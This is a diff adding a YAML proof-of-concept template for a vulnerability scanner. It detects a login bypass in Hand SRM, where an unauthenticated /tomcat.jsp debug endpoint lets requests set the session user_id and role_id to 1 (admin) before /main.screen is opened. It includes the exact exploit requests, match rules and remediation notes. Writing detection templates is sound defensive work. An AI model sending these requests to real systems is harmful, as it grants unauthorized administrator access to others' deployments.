@@ -1,0 +1,98 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0498
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /tomcat.jsp?dataName=role_id&dataValue=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 把会话 role_id 覆写为 1（管理员角色）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /tomcat.jsp?dataName=user_id&dataValue=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 把会话 user_id 覆写为 1（内置管理员）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /main.screen
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 携带被覆写的会话访问后台主页，验证是否直接进入管理界面
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 2
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 2
+    Target: body
+    Condition: not_match
+    Content: (?i)(user-login|login\.jsp|login\.do|window\.location.*login)
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-287
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 汉得SRM tomcat.jsp 任意用户登录绕过
+    Description: |-
+      汉得 SRM（供应商关系管理系统）的 /tomcat.jsp 调试接口未鉴权且可写会话属性：
+      GET /tomcat.jsp?dataName=user_id&dataValue=1 会把当前会话的 user_id/role_id 直接置为 1（内置管理员），
+      随后访问 /main.screen 即以管理员身份进入后台。
+      （**会话覆写 + 后台可达**）：前两步覆写会话（Cookie 由引擎在趟内自动携带），第三步
+      /main.screen 返回 200 且响应**不含登录跳转特征**即判定。已知边界：管理主页若引用 login 字样
+      （退出按钮等）会漏判——本模版用"非登录跳转"判据，属保守判定；命中后请人工确认页面内容。
+    Solution: 删除/禁用 tomcat.jsp 调试接口；升级汉得 SRM 到官方修复版本；审计后台登录日志确认是否已被越权登录。
+    AffectedProducts: 汉得 SRM 供应商关系管理系统
+  en:
+    Name: Hand SRM tomcat.jsp Session-based Login Bypass
+    Description: |-
+      The /tomcat.jsp debug endpoint of Hand SRM (Supplier Relationship Management) is
+      unauthenticated and can write session attributes: GET /tomcat.jsp?dataName=user_id&dataValue=1 sets the
+      session user_id/role_id to 1 (built-in admin), after which /main.screen enters the backend as
+      administrator.
+      Judgment basis (**session overwrite + backend reachability**): the first two steps overwrite the session
+      (cookies auto-carried within the pass); step 3 /main.screen returning 200 **without** login-redirect
+      signatures confirms it. Known limitations: an admin homepage referencing the word login (logout buttons,
+      etc.) causes misses — the "no login redirect" criterion is conservative; review the page content after a
+      hit.
+    Solution: Remove/disable the tomcat.jsp debug endpoint; upgrade Hand SRM to the official fixed version; audit backend login logs for unauthorized access.
+    AffectedProducts: Hand SRM Supplier Relationship Management System
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 3
+SearchText: ""
+Hash: ""
+Vip: 0
